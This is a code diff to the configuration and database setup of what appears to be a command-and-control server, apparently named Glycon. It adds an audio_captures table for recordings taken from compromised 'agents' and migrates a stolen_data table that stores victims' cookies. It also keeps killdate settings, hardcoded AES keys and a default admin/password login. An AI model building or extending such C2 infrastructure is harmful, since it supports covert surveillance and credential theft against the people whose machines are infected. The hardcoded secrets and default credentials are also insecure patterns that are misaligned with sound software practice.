@@ -4,27 +4,30 @@ import sqlite3, secrets
 
 class Config:
     def __init__(self):
-        self.host = "0.0.0.0"
-        self.port = 443
+        self.host = os.getenv("GLYCON_HOST", "0.0.0.0")
+        self.port = int(os.getenv("GLYCON_HTTPS_PORT", "443"))
         self.database = "c2.db"
         self.aes_key = b"32bytekey-ultra-tecure-123456789"
         self.aes_iv = b"16byteiv-9876543"
-        self.upload_folder = "uploads"
-        self.screenshot_folder = "screenshots"
+        self.upload_folder = os.path.abspath(os.path.join(os.path.dirname(__file__), '..', 'uploads'))
+        self.screenshot_folder = os.path.abspath(os.path.join(os.path.dirname(__file__), '..', 'screenshots'))
         self.max_content_length = 500 * 1024 * 1024  # 500MB
         self.secret_key = "mQsjJsMfsW43sdzPf9L2Sr78"
-        self.version = "1.5.4"
-        self.monitor_token = secrets.token_urlsafe(32)  
+        self.monitor_token = secrets.token_urlsafe(32)
 
-        
-       
         # Create required directories
         os.makedirs(self.upload_folder, exist_ok=True)
 
-        #os.makedirs(self.screenshot_folder, exist_ok=True)
-
         # Initialize database
         self.init_db()
+
+    @property
+    def version(self) -> str:
+        try:
+            from bump_version import get_version
+            return get_version()
+        except Exception:
+            return "2.1.4"
 
     def init_db(self):
         conn = sqlite3.connect(self.database)
@@ -101,6 +104,15 @@ class Config:
         ''')
 
         c.execute('''
+            CREATE TABLE IF NOT EXISTS audio_captures (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                agent_id TEXT NOT NULL,
+                audio BLOB,
+                timestamp TEXT NOT NULL
+            )
+        ''')
+
+        c.execute('''
             CREATE TABLE IF NOT EXISTS users (
                 id INTEGER PRIMARY KEY,
                 username TEXT UNIQUE,
@@ -130,6 +142,7 @@ class Config:
                 killdate_enabled INTEGER NOT NULL,
                 killdate TEXT,
                 trusted_certificate INTEGER NOT NULL,
+                file_logging INTEGER NOT NULL DEFAULT 0,
                 aes_key TEXT NOT NULL,
                 aes_iv TEXT NOT NULL,
                 timestamp TEXT NOT NULL
@@ -179,6 +192,12 @@ class Config:
             # Column already exists, ignore error
             pass
 
+        try:
+            c.execute("ALTER TABLE agent_configurations ADD COLUMN file_logging INTEGER NOT NULL DEFAULT 0")
+        except sqlite3.OperationalError:
+            # Column already exists, ignore error
+            pass
+
         c.execute('''
             CREATE TABLE IF NOT EXISTS blocked_logs (
                 id INTEGER PRIMARY KEY AUTOINCREMENT,
@@ -200,27 +219,27 @@ class Config:
         # Migrate blocked_logs table if it exists with old schema
         try:
             # Check if old columns exist
-            c.execute("SELECT timestamp, ip, path FROM blocked_logs LIMIT 1")
+            c.execute("SELECT timestamp, ip, path FROM blocked_logs")
             old_rows = c.fetchall()
-            if old_rows:
-                # Create new table with correct schema
-                c.execute('''
-                    CREATE TABLE blocked_logs_new (
-                        id INTEGER PRIMARY KEY AUTOINCREMENT,
-                        first_seen TEXT NOT NULL,
-                        last_seen TEXT NOT NULL,
-                        ip TEXT NOT NULL UNIQUE,
-                        count INTEGER NOT NULL DEFAULT 1
-                    )
-                ''')
-                # Migrate data
-                for row in old_rows:
-                    timestamp, ip, path = row
-                    c.execute("INSERT OR IGNORE INTO blocked_logs_new (first_seen, last_seen, ip, count) VALUES (?, ?, ?, 1)",
-                             (timestamp, timestamp, ip))
-                # Replace table
-                c.execute("DROP TABLE blocked_logs")
-                c.execute("ALTER TABLE blocked_logs_new RENAME TO blocked_logs")
+            # Create new table with correct schema
+            c.execute("DROP TABLE IF EXISTS blocked_logs_new")
+            c.execute('''
+                CREATE TABLE blocked_logs_new (
+                    id INTEGER PRIMARY KEY AUTOINCREMENT,
+                    first_seen TEXT NOT NULL,
+                    last_seen TEXT NOT NULL,
+                    ip TEXT NOT NULL UNIQUE,
+                    count INTEGER NOT NULL DEFAULT 1
+                )
+            ''')
+            # Migrate data
+            for row in old_rows:
+                timestamp, ip, path = row
+                c.execute("INSERT OR IGNORE INTO blocked_logs_new (first_seen, last_seen, ip, count) VALUES (?, ?, ?, 1)",
+                         (timestamp, timestamp, ip))
+            # Replace table
+            c.execute("DROP TABLE blocked_logs")
+            c.execute("ALTER TABLE blocked_logs_new RENAME TO blocked_logs")
         except sqlite3.OperationalError:
             # Table doesn't exist or already migrated
             pass
@@ -243,6 +262,13 @@ class Config:
         from werkzeug.security import generate_password_hash
         c.execute("INSERT OR IGNORE INTO users VALUES (?, ?, ?, ?)", 
                  (1, "admin", generate_password_hash("password"),"admin@home.no"))
+
+        # Migrate stolen_data table if it exists with old schema (missing data_type)
+        try:
+            c.execute("ALTER TABLE stolen_data ADD COLUMN data_type TEXT DEFAULT 'cookies'")
+        except sqlite3.OperationalError:
+            # Column already exists, ignore error
+            pass
         
         conn.commit()
         conn.close()
